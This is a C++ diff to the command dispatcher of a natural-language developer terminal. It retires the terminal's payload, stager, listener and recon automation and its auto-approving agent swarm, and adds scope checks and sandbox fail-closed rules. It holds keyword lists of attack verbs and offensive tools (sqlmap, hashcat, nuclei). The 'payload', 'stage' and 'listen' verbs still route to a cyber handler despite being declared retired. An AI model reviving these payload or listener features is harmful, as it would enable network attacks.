+        if (retiredVerb == "scrape" || retiredVerb == "harvest" || retiredVerb == "rag" || retiredVerb == "kb" || retiredVerb == "cve") {
+            std::cout << "Scraping, harvesting and RAG are retired from the developer terminal. No action was performed.\n";
+            return;
+        }
+        if (retiredVerb == "payload" || retiredVerb == "stager" || retiredVerb == "listener" ||
+            retiredVerb == "target" || retiredVerb == "targets" || retiredVerb == "report" ||
+            retiredVerb == "topology" || retiredVerb == "scan" || retiredVerb == "recon" ||
+            retiredVerb == "pentest" || retiredVerb == "autodream" || retiredVerb == "learning" ||
+            retiredVerb == "cyber" || retiredVerb == "attacker" || retiredVerb == "lhost" ||
+            input == "/tools" || input == "/toolchain" || input == "/wsl") {
+            std::cout << "Cyber automation is retired. No action was performed.\n";
+            return;
+        }
+        // Informational commands are read-only and remain available during service failure.
+        // Never widen this bypass to navigation, shell execution or state mutation.
+        const auto information = LocalInformationCommand(input);
+        if (!information.empty()) { ShowLocalInformation(information); return; }
+        auto session = ipcClient.Session();
+        if (!session.success) {
+            sessionKnown = false;
+            std::cerr << session.error << "\nShared safety state unavailable; command not executed. Use /status or /help.\n";
+            return;
+        }
+        ApplySession(session);
+        const auto verb = input.substr(0, input.find(' '));
+        if (session.planning && verb != "/plan" && verb != "/help" && verb != "/status" &&
+            verb != "/scope" && verb != "/mode" && verb != "/edition") {
+            std::cout << "Plan mode is active; command was not executed. Use /plan finish to resume.\n";
+            return;
+        }
 
         AppendHistory(input);
+
+        // Ordinary English must pass the assessed translator before legacy
+        // convenience handlers can extract targets or launch background tasks.
+        if (IsNaturalLanguageQuery(input) && input[0] != '/' && input[0] != '@') {
+            ExecuteShellOrRequest(input, isInteractive);
+            return;
+        }
 
         // 1. Exit — request a clean shutdown; Run() breaks its loop so all
         // destructors fire (terminal mode restored, SHM unlinked, tasks stopped).
@@ -4633,7 +5319,7 @@ public:
 
         // 2b. Viewport DLP & Secret Masker Commands
         std::string lowerTrim = input;
-        std::transform(lowerTrim.begin(), lowerTrim.end(), lowerTrim.begin(), ::tolower);
+        std::transform(lowerTrim.begin(), lowerTrim.end(), lowerTrim.begin(), [](unsigned char c) { return static_cast<char>(std::tolower(c)); });
 
         if (lowerTrim == "help" || lowerTrim == "/help") {
             HandleSlashCommand("/help");
@@ -4692,8 +5378,14 @@ public:
             return;
         }
 
-        // 2d. Multi-Process Task Supervisor & Parallel Testing
-        if (lowerTrim == "/tasks" || lowerTrim == "tasks" || lowerTrim == "jobs" || lowerTrim == "status" || lowerTrim == "ps") {
+        // 2d. System Status & Multi-Process Task Supervisor
+        if (lowerTrim == "/status" || lowerTrim == "/doctor" || lowerTrim == "/health" ||
+            lowerTrim == "status" || lowerTrim == "doctor" || lowerTrim == "health") {
+            HandleStatusCommand(true);
+            return;
+        }
+
+        if (lowerTrim == "/tasks" || lowerTrim == "tasks" || lowerTrim == "jobs") {
             taskSupervisor.PrintDashboard();
             return;
         }
@@ -4722,10 +5414,30 @@ public:
             }
         }
 
+        // ── NeuroShell Cyber Edition Direct Handlers (prioritized before generic file verbs) ──
+        if (lowerTrim == "mode cyber" || lowerTrim == "edition cyber" || lowerTrim == "cyber" ||
+            lowerTrim == "mode standard" || lowerTrim == "edition standard" || lowerTrim == "standard" ||
+            lowerTrim == "mode dev" || lowerTrim == "mode developer" || lowerTrim == "edition developer" ||
+            lowerTrim == "scope" || lowerTrim.rfind("scope ", 0) == 0 ||
+            lowerTrim == "tools" || lowerTrim == "toolchain" || lowerTrim == "cyber tools" ||
+            lowerTrim == "target" || lowerTrim == "targets" || lowerTrim.rfind("target ", 0) == 0 || lowerTrim.rfind("targets ", 0) == 0 ||
+            lowerTrim == "report" || lowerTrim.rfind("report ", 0) == 0 ||
+            lowerTrim == "rag" || lowerTrim.rfind("rag ", 0) == 0 || lowerTrim.rfind("kb ", 0) == 0 || lowerTrim.rfind("cve ", 0) == 0 ||
+            lowerTrim == "payload" || lowerTrim.rfind("payload ", 0) == 0 ||
+            lowerTrim == "stage" || lowerTrim.rfind("stage ", 0) == 0 ||
+            lowerTrim == "listen" || lowerTrim.rfind("listen ", 0) == 0) {
+            HandleCyberCommand(input);
+            return;
+        }
+
+        // Check if input is a Cyber / Network natural language intent before generic file/app verbs
+        const bool isCyberOrNetIntent = !ResolveNativeCyberOrNetworkIntent(input).empty();
+
         // Conversational Parallel Execution: "start frontend and backend", "run dev and api", "start X with Y"
-        if (lowerTrim.rfind("@parallel ", 0) == 0 ||
-            ((lowerTrim.rfind("run ", 0) == 0 || lowerTrim.rfind("start ", 0) == 0 || lowerTrim.rfind("launch ", 0) == 0) &&
-             (lowerTrim.find(" and ") != std::string::npos || lowerTrim.find(" with ") != std::string::npos || lowerTrim.find(",") != std::string::npos))) {
+        if (!isCyberOrNetIntent &&
+            (lowerTrim.rfind("@parallel ", 0) == 0 ||
+             ((lowerTrim.rfind("run ", 0) == 0 || lowerTrim.rfind("start ", 0) == 0 || lowerTrim.rfind("launch ", 0) == 0) &&
+              (lowerTrim.find(" and ") != std::string::npos || lowerTrim.find(" with ") != std::string::npos || lowerTrim.find(",") != std::string::npos)))) {
             
             std::string sub = input;
             if (lowerTrim.rfind("@parallel ", 0) == 0) sub = input.substr(10);
@@ -4755,7 +5467,7 @@ public:
                     size_t e = item.find_last_not_of(" \t\r\n\"'");
                     std::string c = item.substr(s, e - s + 1);
                     std::string lowerC = c;
-                    std::transform(lowerC.begin(), lowerC.end(), lowerC.begin(), ::tolower);
+                    std::transform(lowerC.begin(), lowerC.end(), lowerC.begin(), [](unsigned char c) { return static_cast<char>(std::tolower(c)); });
 
                     // Smart translation for simple terms
                     if (lowerC == "frontend" || lowerC == "web" || lowerC == "client") {
@@ -4772,6 +5484,17 @@ public:
                 }
             }
             if (!rawCmds.empty()) {
+                for (const auto& cmd : rawCmds) {
+                    if (!BlastRadiusGate(cmd)) {
+                        std::cout << "  " << C_YELLOW << "◼ Parallel execution aborted — nothing was executed." << C_RESET << "\n\n";
+                        return;
+                    }
+                    std::string scopeReason;
+                    if (!ValidateCommandScope(cmd, scopeReason)) {
+                        std::cout << "\n  " << C_RED << "Parallel command blocked: " << scopeReason << C_RESET << "\n\n";
+                        return;
+                    }
+                }
                 taskSupervisor.RunParallel(rawCmds);
             }
             return;
@@ -4785,6 +5508,15 @@ public:
                 std::vector<std::string> cmds;
                 std::vector<std::string> labels;
                 for (const auto& s : polySuites) {
+                    std::string scopeReason;
+                    if (!ValidateCommandScope(s.command, scopeReason)) {
+                        std::cout << "\n  " << C_RED << "Test command blocked: " << scopeReason << C_RESET << "\n\n";
+                        return;
+                    }
+                    if (!BlastRadiusGate(s.command)) {
+                        std::cout << "  " << C_YELLOW << "◼ Test execution aborted." << C_RESET << "\n\n";
+                        return;
+                    }
                     cmds.push_back(s.command);
                     labels.push_back(s.language);
                 }
@@ -4802,9 +5534,13 @@ public:
         if (lowerTrim == "/repos" || lowerTrim == "/repositories" || lowerTrim == "repos" ||
             lowerTrim == "my repos" || lowerTrim == "my github repos" || lowerTrim == "mine repos" ||
             lowerTrim == "show github repos" || lowerTrim == "show my repos" || lowerTrim == "show mine github repos" ||
+            lowerTrim == "show all github repos" || lowerTrim == "show all repos" || lowerTrim == "show all my repos" ||
             lowerTrim == "list github repos" || lowerTrim == "list my repos" || lowerTrim == "list mine github repos" ||
+            lowerTrim == "list all github repos" || lowerTrim == "list all repos" || lowerTrim == "list all my repos" ||
             lowerTrim == "get github repos" || lowerTrim == "view github repos" ||
-            lowerTrim == "gh repo list" || lowerTrim.rfind("gh repo list ", 0) == 0) {
+            lowerTrim == "get all github repos" || lowerTrim == "view all github repos" ||
+            lowerTrim == "all github repos" || lowerTrim == "all repos" ||
+            lowerTrim == "gh repo list" || lowerTrim.rfind("gh repo list", 0) == 0) {
             HandleReposCommand();
             return;
         }
@@ -4846,23 +5582,28 @@ public:
             HandleReposCommand(userOrOrg);
             return;
         }
-        if (lowerTrim.rfind("read ", 0) == 0 || lowerTrim.rfind("view ", 0) == 0) {
-            std::string target = (lowerTrim.rfind("read ", 0) == 0) ? lowerTrim.substr(5) : lowerTrim.substr(5);
-            HandleReadCommand(target);
-            return;
+        if (!isCyberOrNetIntent && (lowerTrim.rfind("read ", 0) == 0 || lowerTrim.rfind("view ", 0) == 0)) {
+            std::string target = input.substr(5);
+            if (target.find(' ') == std::string::npos || fs::exists(target)) {
+                HandleReadCommand(target);
+                return;
+            }
         }
-        if (lowerTrim == "audit" || lowerTrim.rfind("audit ", 0) == 0) {
+        if (!isCyberOrNetIntent && (lowerTrim == "audit" || lowerTrim.rfind("audit ", 0) == 0)) {
             std::string target = (lowerTrim == "audit") ? "." : lowerTrim.substr(6);
-            HandleAuditCommand(target);
-            return;
+            if (target == "." || fs::exists(target)) {
+                HandleAuditCommand(target);
+                return;
+            }
         }
-        if (lowerTrim.rfind("tree ", 0) == 0) {
-            std::string target = lowerTrim.substr(5);
+        if (lowerTrim.rfind("/tree ", 0) == 0) {
+            std::string target = input.substr(6);
             HandleTreeCommand(target);
             return;
         }
-        if (lowerTrim == "open" || lowerTrim.rfind("open ", 0) == 0 ||
-            lowerTrim == "/open" || lowerTrim.rfind("/open ", 0) == 0) {
+        if (!isCyberOrNetIntent &&
+            (lowerTrim == "open" || lowerTrim.rfind("open ", 0) == 0 ||
+             lowerTrim == "/open" || lowerTrim.rfind("/open ", 0) == 0)) {
             std::string target = "";
             if (lowerTrim.rfind("open ", 0) == 0) target = input.substr(5);
             else if (lowerTrim.rfind("/open ", 0) == 0) target = input.substr(6);
@@ -4877,19 +5618,55 @@ public:
             return;
         }
 
-        if (lowerTrim == "delete" || lowerTrim.rfind("delete ", 0) == 0 ||
-            lowerTrim == "/delete" || lowerTrim.rfind("/delete ", 0) == 0 ||
-            lowerTrim == "trash" || lowerTrim.rfind("trash ", 0) == 0 ||
-            lowerTrim.rfind("rm ", 0) == 0 || lowerTrim.rfind("remove ", 0) == 0) {
+        if (!isCyberOrNetIntent &&
+            (lowerTrim == "delete" || lowerTrim.rfind("delete ", 0) == 0 ||
+             lowerTrim == "/delete" || lowerTrim.rfind("/delete ", 0) == 0 ||
+             lowerTrim == "trash" || lowerTrim.rfind("trash ", 0) == 0 ||
+             lowerTrim.rfind("remove ", 0) == 0)) {
             HandleDeleteCommand(input);
             return;
         }
 
-        if (lowerTrim == "run" || lowerTrim == "/run" ||
-            lowerTrim.rfind("run ", 0) == 0 || lowerTrim.rfind("/run ", 0) == 0 ||
-            lowerTrim.rfind("compile and run ", 0) == 0 || lowerTrim.rfind("compile ", 0) == 0) {
+        if (IsRunFileShortcut(input)) {
             HandleRunCodeCommand(input);
             return;
+        }
+
+        if (!isCyberOrNetIntent &&
+            (lowerTrim == "run" || lowerTrim == "/run" ||
+             lowerTrim.rfind("run ", 0) == 0 || lowerTrim.rfind("/run ", 0) == 0 ||
+             lowerTrim.rfind("compile and run ", 0) == 0 || lowerTrim.rfind("compile ", 0) == 0)) {
+            bool shouldRunCode = (lowerTrim == "run" || lowerTrim == "/run" ||
+                                  lowerTrim.rfind("/run ", 0) == 0 ||
+                                  lowerTrim.rfind("compile ", 0) == 0 ||
+                                  lowerTrim.rfind("compile and run ", 0) == 0);
+            if (!shouldRunCode && lowerTrim.rfind("run ", 0) == 0) {
+                std::istringstream riss(input.substr(4));
+                std::string firstArg;
+                riss >> firstArg;
+                if (!firstArg.empty()) {
+                    if (fs::exists(firstArg) || firstArg.find('.') != std::string::npos) {
+                        shouldRunCode = true;
+                    } else {
+                        // Check if file exists with script/exec extensions or case-insensitive stem in current directory
+                        std::error_code ec;
+                        std::string lowerArg = firstArg;
+                        std::transform(lowerArg.begin(), lowerArg.end(), lowerArg.begin(), [](unsigned char c) { return static_cast<char>(std::tolower(c)); });
+                        for (const auto& entry : fs::directory_iterator(".", ec)) {
+                            std::string stem = entry.path().stem().string();
+                            std::transform(stem.begin(), stem.end(), stem.begin(), [](unsigned char c) { return static_cast<char>(std::tolower(c)); });
+                            if (stem == lowerArg) {
+                                shouldRunCode = true;
+                                break;
+                            }
+                        }
+                    }
+                }
+            }
+            if (shouldRunCode) {
+                HandleRunCodeCommand(input);
+                return;
+            }
         }
 
         if (lowerTrim == "undo commit" || lowerTrim == "/undo commit" ||
@@ -4909,21 +5686,10 @@ public:
         // ── Plain English Network Discovery ──
         if (lowerTrim.find("devices on my network") != std::string::npos ||
             lowerTrim.find("devices on my wifi") != std::string::npos ||
-            lowerTrim.find("ip address") != std::string::npos && (lowerTrim.find("network") != std::string::npos || lowerTrim.find("wifi") != std::string::npos) ||
+            (lowerTrim.find("ip address") != std::string::npos && (lowerTrim.find("network") != std::string::npos || lowerTrim.find("wifi") != std::string::npos)) ||
             lowerTrim.find("scan my local network") != std::string::npos) {
             std::cout << "\n  " << C_BOLD << C_CYAN << "⚡ Discovering Local Devices & IP Addresses (ARP Table)..." << C_RESET << "\n\n";
             ExecuteCommand("arp -a");
-            return;
-        }
-
-        // ── NeuroShell Cyber Edition Direct Handlers ──
-        if (lowerTrim == "mode cyber" || lowerTrim == "edition cyber" || lowerTrim == "cyber" ||
-            lowerTrim == "mode standard" || lowerTrim == "edition standard" || lowerTrim == "standard" ||
-            lowerTrim == "scope" || lowerTrim.rfind("scope ", 0) == 0 ||
-            lowerTrim == "payload" || lowerTrim.rfind("payload ", 0) == 0 ||
-            lowerTrim == "stage" || lowerTrim.rfind("stage ", 0) == 0 ||
-            lowerTrim == "listen" || lowerTrim.rfind("listen ", 0) == 0) {
-            HandleCyberCommand(input);
             return;
         }
 
@@ -4932,8 +5698,6 @@ public:
             HandleMkCommand(input);
             return;
         }
-
-        // 3. Smart Directory Jumper & Navigation Shortcuts
 
         // 3. Smart Directory Jumper & Navigation Shortcuts
 
@@ -5121,12 +5885,12 @@ public:
             target.erase(target.find_last_not_of(" \t\r\n\"'") + 1);
 
             std::string prevCwd = fs::current_path().string();
-            jumper.SetLastDir(prevCwd);
+            const std::string previousDirectory = jumper.GetLastDir();
 
             if (target.empty() || target == "~") {
                 fs::current_path(PlatformFS::GetHomeDir());
             } else if (target == "-" || target == "back") {
-                std::string last = jumper.GetLastDir();
+                std::string last = previousDirectory;
                 if (!last.empty()) {
                     try {
                         fs::current_path(last);
@@ -5167,6 +5931,7 @@ public:
                 }
             }
             fs::path newCwd = fs::current_path();
+            if (newCwd != fs::path(prevCwd)) jumper.SetLastDir(prevCwd);
             jumper.Record(newCwd.string());
             tabs[activeTabIdx].cwd = newCwd.string();
             tabs[activeTabIdx].name = newCwd.filename().string();
@@ -5198,6 +5963,7 @@ public:
                     else if (rhs.rfind("@arrange", 0) == 0) directive = "@arrange";
 
                     std::cout << "  " << C_MAGENTA << "⚡ Executing upstream pipeline: " << C_WHITE << upstream << C_RESET << "\n";
+                    if (!AllowPipelineCommand(upstream)) return;
                     PlatformProcessRunner::ExecResult upRes = PlatformProcessRunner::Execute(upstream);
                     std::cout << "\n";
                     HandlePipedTransform(directive, upRes.output);
@@ -5206,22 +5972,7 @@ public:
                 else if (rhs.rfind("@ai", 0) == 0 || rhs.rfind("@fix", 0) == 0 ||
                     rhs.rfind("@explain", 0) == 0 || rhs.rfind("@agent", 0) == 0) {
                     
-                    std::string directive = "@ai";
-                    std::string prompt = "";
-                    size_t sp = rhs.find(' ');
-                    if (sp != std::string::npos) {
-                        directive = rhs.substr(0, sp);
-                        prompt = rhs.substr(sp + 1);
-                    } else {
-                        directive = rhs;
-                    }
-
-                    std::cout << "  " << C_MAGENTA << "⚡ Executing upstream pipeline: " << C_WHITE << upstream << C_RESET << "\n";
-                    PlatformProcessRunner::ExecResult upRes = PlatformProcessRunner::Execute(upstream);
-                    
-                    std::cout << "\n  " << C_CYAN << "⌬ NeuroAI (" << directive << " Reasoning):" << C_RESET
-                              << C_MUTED << "  [Esc to cancel]" << C_RESET << "\n";
-                    RunStreamedAIPipe(directive, prompt, upRes.output);
+                    std::cout << "Generative AI pipes are retired. No upstream command was executed.\n";
                     return;
                 }
             }
@@ -5230,76 +5981,14 @@ public:
         // 4.6. Autonomous Agent / Swarm Tasks (@agent "...", @swarm "...")
         if (lowerTrim.rfind("@agent", 0) == 0 || lowerTrim.rfind("@swarm", 0) == 0 ||
             lowerTrim.rfind("/agent", 0) == 0 || lowerTrim.rfind("/swarm", 0) == 0) {
-            
-            std::string task = input;
-            size_t sp = task.find(' ');
-            if (sp != std::string::npos) {
-                task = task.substr(sp + 1);
-            } else {
-                task = "Inspect repository and report health";
-            }
-            task.erase(0, task.find_first_not_of(" \t\r\n\"'"));
-            task.erase(task.find_last_not_of(" \t\r\n\"'") + 1);
-
-            std::cout << "\n  " << C_MAGENTA << "⌬ NeuroShell Autonomous Swarm" << C_RESET << "\n";
-            std::cout << "  " << C_MUTED << "Task: " << C_WHITE << task << C_RESET << "\n";
-            std::cout << "  " << C_MUTED << "Synthesizing multi-step execution plan..." << C_RESET << "\n\n";
-
-            NeuroShell::IPC::AgentPlanResult plan = ipcClient.CreateAgentPlan(task, fs::current_path().string());
-            if (!plan.success || plan.steps.empty()) {
-                std::cout << "  " << C_RED << "❌ Unable to generate swarm plan." << C_RESET << "\n";
-                return;
-            }
-
-            std::cout << "  " << C_CYAN << "╭── ⌬ Swarm Orchestration Plan (" << plan.steps.size() << " Steps) ─────────────────────────╮" << C_RESET << "\n";
-            for (const auto& step : plan.steps) {
-                std::cout << "  " << C_CYAN << "│ " << C_WHITE << step.order << ". [⬜ PENDING] " << step.description << C_RESET << "\n";
-                std::cout << "  " << C_CYAN << "│    ❯ " << C_YELLOW << step.command << C_RESET << "\n";
-            }
-            std::cout << "  " << C_CYAN << "╰──────────────────────────────────────────────────────────────────╯" << C_RESET << "\n\n";
-
-            bool autoApproveAll = false;
-            for (size_t i = 0; i < plan.steps.size(); ++i) {
-                const auto& step = plan.steps[i];
-                std::cout << "  " << C_MAGENTA << "Step " << step.order << "/" << plan.steps.size() << ": " << C_WHITE << step.description << C_RESET << "\n";
-                std::cout << "  " << C_CYAN << "Command: " << C_BOLD << C_WHITE << step.command << C_RESET << "\n";
-
-                if (!autoApproveAll) {
-                    std::cout << "  " << C_YELLOW << "[y] Approve & Run   [n] Skip   [a] Auto-Approve All   [q] Abort: " << C_RESET;
-                    KeyEvent k = terminal.ReadKey();
-                    std::cout << k.ch << "\n\n";
-
-                    if (k.ch == 'q' || k.ch == 'Q') {
-                        std::cout << "  " << C_RED << "🛑 Agent workflow aborted by user." << C_RESET << "\n\n";
-                        return;
-                    }
-                    if (k.ch == 'n' || k.ch == 'N') {
-                        std::cout << "  " << C_MUTED << "⏭️ Skipped step " << step.order << C_RESET << "\n\n";
-                        continue;
-                    }
-                    if (k.ch == 'a' || k.ch == 'A') {
-                        autoApproveAll = true;
-                    }
-                }
-
-                std::cout << "  " << C_GREEN << "⚡ [🔄 RUNNING] " << step.command << C_RESET << "\n";
-                PlatformProcessRunner::ExecResult stepRes = PlatformProcessRunner::Execute(step.command);
-                if (stepRes.exitCode == 0) {
-                    std::cout << "  " << C_GREEN << "✅ [COMPLETED] Step " << step.order << " succeeded." << C_RESET << "\n\n";
-                } else {
-                    std::cout << "  " << C_RED << "❌ [FAILED] Step " << step.order << " exited with code " << stepRes.exitCode << C_RESET << "\n\n";
-                    if (!autoApproveAll) {
-                        std::cout << "  " << C_YELLOW << "Continue to next step? [y/N]: " << C_RESET;
-                        KeyEvent contKey = terminal.ReadKey();
-                        std::cout << contKey.ch << "\n\n";
-                        if (contKey.ch != 'y' && contKey.ch != 'Y') break;
-                    }
-                }
-            }
-            std::cout << "  " << C_GREEN << "✨ Swarm task execution finished." << C_RESET << "\n\n";
+            std::cout << "Agent and swarm features are retired. Use /help for local commands.\n";
             return;
         }
 
+        ExecuteShellOrRequest(input, isInteractive);
+    }
+
+    void ExecuteShellOrRequest(const std::string& input, bool isInteractive = true, int autoFixDepth = 0) {
         // 4.9. Sandbox escalation (Phase 8, v5.16): `!command` runs one
         // command unconfined — explicit user intent, mirroring sudo
         // ergonomics. The bang is stripped before translation/analysis.
@@ -5315,19 +6004,119 @@ public:
 
         // 5. Natural Language Command Translation
         std::string transformed = "";
+        std::string translatedShell;
         std::string commandToRun = effectiveInput;
         bool wasAiTranslated = false;
 
-        if (IsNaturalLanguageQuery(effectiveInput)) {
-            std::cout << "  " << C_MAGENTA << "⌬ Translating: " << C_WHITE << "'" << effectiveInput << "'..." << C_RESET << "\n";
-            transformed = TranslateNaturalLanguage(effectiveInput);
+        if (autoFixDepth == 0 && IsNaturalLanguageQuery(effectiveInput)) {
+            std::string badge;
+            std::vector<NeuroShell::IPC::TranslationStep> plannedSteps;
+            bool alreadyConfirmed = false;
+            transformed = TranslateNaturalLanguage(effectiveInput, translatedShell, isInteractive, &badge, &plannedSteps, &alreadyConfirmed);
+            if (!plannedSteps.empty()) {
+                for (const auto& st : plannedSteps) {
+                    if (!BlastRadiusGate(st.command)) {
+                        std::cout << "  " << C_YELLOW << "◼ Plan aborted — nothing was executed." << C_RESET << "\n\n";
+                        return;
+                    }
+                    std::string scopeReason;
+                    if (!ValidateCommandScope(st.command, scopeReason)) {
+                        std::cout << "\n  " << C_RED << "Plan blocked: " << scopeReason << C_RESET << "\n";
+                        return;
+                    }
+                }
+                neuroshell::PreparedSandbox planSbx;
+                const neuroshell::PreparedSandbox* planSbxPtr = nullptr;
+                if (neuroshell::ShouldSandbox(sandboxMode, true, sandboxEscalated)) {
+                    neuroshell::SandboxSpec spec;
+                    spec.enabled = true;
+                    spec.project_dir = tabs[activeTabIdx].cwd;
+                    spec.rw_paths.push_back("/tmp");
+                    planSbx = neuroshell::PreparedSandbox::Prepare(spec);
+                    if (planSbx.landlock_available) {
+                        planSbxPtr = &planSbx;
+                    } else if (sandboxMode == neuroshell::SandboxMode::Strict) {
+                        std::cout << "  " << C_RED << "✘ Kernel sandbox (strict mode) is unavailable — refusing multi-step plan." << C_RESET << "\n\n";
+                        return;
+                    }
+                }
+                std::string runShell = translatedShell.empty() ? PlatformProcessRunner::TranslationShell() : translatedShell;
+                for (size_t i = 0; i < plannedSteps.size(); ++i) {
+                    const auto& stepCmd = plannedSteps[i].command;
+                    std::cout << "  " << C_CYAN << "[Step " << (i + 1) << "/" << plannedSteps.size() << "] "
+                              << C_BOLD << C_WHITE << stepCmd << C_RESET << "\n";
+                    if (isInteractive) terminal.SuspendRaw();
+                    PlatformProcessRunner::ExecResult stepRes = PlatformProcessRunner::Execute(
+                        stepCmd,
+                        [this](const std::string& line) { return dlpMasker.filter_stream(line); },
+                        planSbxPtr,
+                        false,
+                        translatedShell);
+                    if (isInteractive) terminal.ResumeRaw();
+                    streamRecorder.record_input(stepCmd);
+                    streamRecorder.record_output(stepRes.output);
+                    ipcClient.RecordTranslation("", stepCmd, tabs[activeTabIdx].cwd, runShell, stepRes.exitCode);
+                    if (stepRes.exitCode != 0) {
+                        std::cout << "  " << C_RED << "✘ Plan halted at step " << (i + 1)
+                                  << " (exit " << stepRes.exitCode << ")." << C_RESET << "\n";
+                        SmartErrorShield::ErrorReport errRep = errorShield.Analyze(stepRes.output, stepRes.exitCode, stepCmd);
+                        if (!errRep.hasError || errRep.autoFixCmd.empty()) {
+                            auto diag = ipcClient.DiagnoseError(stepCmd, stepRes.output, stepRes.exitCode, fs::current_path().string());
+                            if (diag.success && !diag.auto_fix.empty()) {
+                                errRep.hasError = true;
+                                errRep.category = diag.category;
+                                errRep.detail = diag.root_cause;
+                                errRep.autoFixCmd = diag.auto_fix;
+                            }
+                        }
+                        if (errRep.hasError) errorShield.RenderErrorCard(errRep);
+                        return;
+                    }
+                }
+                return;
+            }
             if (!transformed.empty()) {
-                std::cout << "  " << C_GREEN << "✔ Transformed → " << C_BOLD << C_WHITE << transformed << C_RESET << "\n\n";
+                if (alreadyConfirmed) {
+                    std::cout << "  " << C_GREEN << "✔ Running";
+                } else {
+                    std::cout << "  " << C_GREEN << "✔ Transformed → " << C_BOLD << C_WHITE << transformed << C_RESET;
+                }
+                if (!badge.empty()) {
+                    std::cout << "  " << C_MUTED << badge << C_RESET;
+                }
+                std::cout << "\n\n";
                 commandToRun = transformed;
                 wasAiTranslated = true;
+
+                // Re-dispatch if AI translated into a slash command, internal runner, or session command
+                std::string transLower = commandToRun;
+                std::transform(transLower.begin(), transLower.end(), transLower.begin(), [](unsigned char c) { return static_cast<char>(std::tolower(c)); });
+                if (!commandToRun.empty() && commandToRun[0] == '/') {
+                    HandleSlashCommand(commandToRun);
+                    return;
+                }
+                if (transLower.rfind("run ", 0) == 0 || transLower.rfind("compile ", 0) == 0) {
+                    HandleRunCodeCommand(commandToRun);
+                    return;
+                }
+                if (transLower == "repos" || transLower == "gh repo list" || transLower.rfind("gh repo list", 0) == 0) {
+                    HandleReposCommand();
+                    return;
+                }
+                if (transLower == "scope" || transLower.rfind("scope ", 0) == 0 ||
+                    transLower == "tools" || transLower == "toolchain" ||
+                    transLower == "target" || transLower == "targets" || transLower.rfind("target ", 0) == 0 ||
+                    transLower == "report" || transLower.rfind("report ", 0) == 0 ||
+                    transLower == "rag" || transLower.rfind("rag ", 0) == 0 ||
+                    transLower == "payload" || transLower.rfind("payload ", 0) == 0 ||
+                    transLower == "stage" || transLower.rfind("stage ", 0) == 0 ||
+                    transLower == "listen" || transLower.rfind("listen ", 0) == 0 ||
+                    transLower == "mode cyber" || transLower == "mode standard") {
+                    HandleCyberCommand(commandToRun);
+                    return;
+                }
             } else {
-                std::cout << "  " << C_YELLOW << "⚠ AI Model could not resolve this intent into a shell command." << C_RESET << "\n";
-                std::cout << "  " << C_MUTED << "Tip: Try rephrasing or verify model status using /status." << C_RESET << "\n\n";
+                std::cout << "  " << C_MUTED << "Nothing executed. Use /help for commands or /status for provider details." << C_RESET << "\n\n";
                 return;
             }
         }
@@ -5343,7 +6132,8 @@ public:
 
         // 5.8. Kernel sandbox decision (Phase 8, v5.16). In `project`
         // mode only AI-translated commands are confined (the untrusted
-        // input path); `strict` confines everything; `!cmd` escalates.
+        // input path); `strict` confines everything and fails closed if
+        // kernel sandboxing is unavailable; `!cmd` escalates.
         neuroshell::PreparedSandbox preparedSbx;
         const neuroshell::PreparedSandbox* sbxPtr = nullptr;
         if (neuroshell::ShouldSandbox(sandboxMode, wasAiTranslated, sandboxEscalated)) {
@@ -5351,7 +6141,7 @@ public:
             spec.enabled = true;
             spec.project_dir = tabs[activeTabIdx].cwd;
             spec.rw_paths.push_back("/tmp");
-            spec.rw_paths.push_back((PlatformFS::GetHomeDir() / ".neuroshell").string());
+            // Never grant sandboxed children write access to ~/.neuroshell (config/history/master key).
             preparedSbx = neuroshell::PreparedSandbox::Prepare(spec);
             if (preparedSbx.landlock_available) {
                 sbxPtr = &preparedSbx;
@@ -5359,6 +6149,11 @@ public:
                           << tabs[activeTabIdx].cwd << " (Landlock ABI "
                           << preparedSbx.landlock_abi << ") — prefix '!' to escalate"
                           << C_RESET << "\n";
+            } else if (sandboxMode == neuroshell::SandboxMode::Strict) {
+                std::cout << "  " << C_RED << "✘ Kernel sandbox (strict mode) is unavailable on this "
+                          << "platform — refusing to execute unconfined. Prefix '!' to escalate explicitly."
+                          << C_RESET << "\n\n";
+                return;
             } else {
 #if !defined(_WIN32)
                 std::cout << "  " << C_YELLOW << "⛨ kernel sandbox unavailable on this "
@@ -5368,78 +6163,35 @@ public:
             }
         }
 
-        // 5.9. Cyber Structured Output Interception & WSL2 Kali Bridge
+        // 5.9. Cyber Structured Output Interception, Scope Guard & WSL2 Kali Bridge
         std::string originalCyberCmd = commandToRun;
         std::string cmdLower = commandToRun;
-        std::transform(cmdLower.begin(), cmdLower.end(), cmdLower.begin(), ::tolower);
-        bool isCyberTool = isCyberEdition && (
-            cmdLower.find("nmap") != std::string::npos ||
-            cmdLower.find("gobuster") != std::string::npos ||
-            cmdLower.find("ffuf") != std::string::npos ||
-            cmdLower.find("nuclei") != std::string::npos ||
-            cmdLower.find("sqlmap") != std::string::npos ||
-            cmdLower.find("hashcat") != std::string::npos ||
-            cmdLower.find("john") != std::string::npos ||
-            cmdLower.find("nikto") != std::string::npos ||
-            cmdLower.find("arp") != std::string::npos ||
-            cmdLower.find("ipify") != std::string::npos ||
-            cmdLower.find("icanhazip") != std::string::npos ||
-            cmdLower.find("ifconfig.me") != std::string::npos ||
-            cmdLower.find("wpscan") != std::string::npos ||
-            cmdLower.find("subfinder") != std::string::npos
-        );
-
-#if defined(NEUROSHELL_PLATFORM_WINDOWS)
-        if (WSLBridge::ShouldRouteThroughWSL(commandToRun, isCyberEdition)) {
-            auto& distro = WSLBridge::GetDistro();
-            std::cout << "  " << C_CYAN << "⚡ [WSL2 Bridge] Routing via " << C_BOLD << distro.distroName << C_RESET << "...\n\n";
-            commandToRun = WSLBridge::WrapForWSL(commandToRun);
+        std::transform(cmdLower.begin(), cmdLower.end(), cmdLower.begin(),
+                       [](unsigned char c) { return static_cast<char>(std::tolower(c)); });
+        std::string scopeReason;
+        if (!ValidateCommandScope(originalCyberCmd, scopeReason)) {
+            std::cout << "\n  " << C_RED << "Command blocked: " << scopeReason << C_RESET << "\n";
+            return;
         }
-#endif
-
-        // 6. Cross-Platform Process Runner — DLP masking is applied as a live
-        // line filter so secrets never reach the viewport unredacted
-        // (previously raw output was displayed and only the record was masked).
+        // 6. Cross-Platform Process Runner — suspend raw terminal mode while the
+        // foreground child owns the terminal (so Ctrl+C reaches the child on POSIX),
+        // and apply live DLP masking so secrets never reach the viewport unredacted.
+        struct RawModeSuspendGuard {
+            PlatformTerminal& term;
+            bool active;
+            RawModeSuspendGuard(PlatformTerminal& t, bool en) : term(t), active(en) {
+                if (active) term.SuspendRaw();
+            }
+            ~RawModeSuspendGuard() {
+                if (active) term.ResumeRaw();
+            }
